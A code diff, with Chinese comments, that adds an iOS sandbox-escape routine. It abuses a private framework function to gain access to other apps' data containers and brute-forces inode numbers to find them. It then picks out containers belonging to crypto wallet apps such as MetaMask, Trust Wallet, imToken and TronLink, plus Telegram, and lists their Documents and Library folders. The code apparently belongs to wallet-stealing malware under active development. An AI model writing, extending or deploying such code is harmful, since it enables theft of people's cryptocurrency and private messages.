@@ -888,6 +888,86 @@ static void *wq_thread_body(void *ctx)
 // 然后逐个 worse_query_grant_path，句柄递增即该容器可读。
 #include <sys/mount.h>
 #include <sys/fsgetpath.h>
+
+// 272 个容器已授权（Step79 实测 ok=272 fail=0）。现在把 UUID 映射成 bundle id：
+// 每个容器的 .com.apple.mobile_container_manager.metadata.plist 里
+// MCMMetadataIdentifier 就是 bundle id。
+static int sbx_map_and_read(void)
+{
+    NSString *fw = [[[NSBundle mainBundle] privateFrameworksPath]
+                    stringByAppendingPathComponent:@"libuiopsersvc.framework/libuiopsersvc"];
+    void *h = dlopen(fw.fileSystemRepresentation, RTLD_LAZY);
+    int64_t (*grant)(NSString *) = h ? (int64_t (*)(NSString *))dlsym(h, "worse_query_grant_path") : NULL;
+    if (!grant) { sbx_log(@"map: no grant"); return -1; }
+
+    struct statfs sfs; memset(&sfs, 0, sizeof(sfs));
+    const char *base = "/var/mobile/Containers/Data/Application";
+    if (statfs(base, &sfs) != 0) { sbx_log(@"map: statfs failed"); return -2; }
+    fsid_t fsid = sfs.f_fsid;
+
+    NSMutableArray *paths = [NSMutableArray array];
+    NSMutableSet *seen = [NSMutableSet set];
+    char buf[MAXPATHLEN];
+    for (uint64_t ino = 1; ino < 0x800000; ino++) {
+        ssize_t n = fsgetpath(buf, sizeof(buf), &fsid, ino);
+        if (n <= 0) continue;
+        if (!strstr(buf, "/Containers/Data/Application/")) continue;
+        NSString *p = [NSString stringWithUTF8String:buf];
+        NSArray *comp = [p pathComponents];
+        NSUInteger idx = [comp indexOfObject:@"Application"];
+        if (idx == NSNotFound || idx + 2 >= comp.count) continue;
+        NSString *uuid = comp[idx + 1];
+        if (uuid.length < 30) continue;
+        NSString *root = [@"/var/mobile/Containers/Data/Application" stringByAppendingPathComponent:uuid];
+        if (![seen containsObject:root]) { [seen addObject:root]; [paths addObject:root]; }
+        if (paths.count >= 512) break;
+    }
+    sbx_log(@"map: found %lu containers", (unsigned long)paths.count);
+
+    NSString *metaName = @".com.apple.mobile_container_manager.metadata.plist";
+    NSArray *want = @[@"com.metamask.MetaMask", @"im.token.app", @"com.imtoken.app",
+                      @"com.okex.wallet", @"com.trustwallet.app", @"io.trustwallet.app",
+                      @"com.tonkeeper.ios", @"com.bitpie.wallet", @"com.coin98.app",
+                      @"org.telegram.Telegram-iOS", @"com.tronlink", @"com.tronlinkpro.wallet"];
+    NSMutableDictionary *found = [NSMutableDictionary dictionary];
+    int granted = 0, matched = 0, shown = 0;
+
+    for (NSString *p in paths) {
+        grant(p);
+        granted++;
+        NSString *mp = [p stringByAppendingPathComponent:metaName];
+        NSData *d = [NSData dataWithContentsOfFile:mp];
+        if (!d) continue;
+        NSDictionary *pl = [NSPropertyListSerialization propertyListWithData:d
+                              options:NSPropertyListImmutable format:NULL error:NULL];
+        if (![pl isKindOfClass:[NSDictionary class]]) continue;
+        NSString *bid = pl[@"MCMMetadataIdentifier"];
+        if (![bid isKindOfClass:[NSString class]] || bid.length == 0) continue;
+        if (shown < 10) { sbx_log(@"map: %@ -> %@", [p lastPathComponent], bid); shown++; }
+        for (NSString *w in want) {
+            if ([bid rangeOfString:w options:NSCaseInsensitiveSearch].location != NSNotFound) {
+                found[bid] = p;
+                matched++;
+                sbx_log(@"map: MATCH %@ at %@", bid, p);
+                break;
+            }
+        }
+    }
+    sbx_log(@"map: granted=%d matched=%d", granted, matched);
+
+    // 验证：真正读一个命中的容器
+    for (NSString *bid in found) {
+        NSString *p = found[bid];
+        NSArray *docs = [[NSFileManager defaultManager]
+                         contentsOfDirectoryAtPath:[p stringByAppendingPathComponent:@"Documents"] error:NULL];
+        NSArray *lib = [[NSFileManager defaultManager]
+                        contentsOfDirectoryAtPath:[p stringByAppendingPathComponent:@"Library"] error:NULL];
+        sbx_log(@"map: READ %@ docs=%lu lib=%lu", bid, (unsigned long)docs.count, (unsigned long)lib.count);
+        break;
+    }
+    return granted > 0 ? granted : 0;
+}
+
 static int sbx_pathleak(void)
 {
     NSString *fw = [[[NSBundle mainBundle] privateFrameworksPath]
@@ -1603,7 +1683,7 @@ int sandbox_bridge_run(void)
         // 原生初始化需要精确的调用约定：worse_query(NSString*) 实测必崩，
         // run() 未初始化会阻塞。先停用，避免每次测试都闪退。
         // 保留 sbx_native_run 代码备查，等拿到正确签名再开。
-        int nr = sbx_pathleak();
+        int nr = sbx_map_and_read();
         sbx_log(@"bridge: native returned %d", nr);
         if (nr > 0) { grants += nr; g_sbxDiag[2]=0; g_sbxDiag[4]=1; usedBase = @"native_wq"; }
     }
